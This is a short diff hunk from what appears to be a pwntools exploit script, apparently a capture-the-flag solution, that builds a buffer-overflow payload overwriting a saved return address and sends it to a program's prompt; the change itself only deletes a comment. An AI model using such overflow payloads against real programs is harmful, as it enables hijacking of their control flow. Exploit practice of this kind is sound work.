@@ -132,7 +132,6 @@ bof = flat(
     b'\0'*0x30,
     p64(0x404180 ), # saved rip 2
     b'\0'*0x210,
-     # something
 )
 sa(b'> ', bof)
 
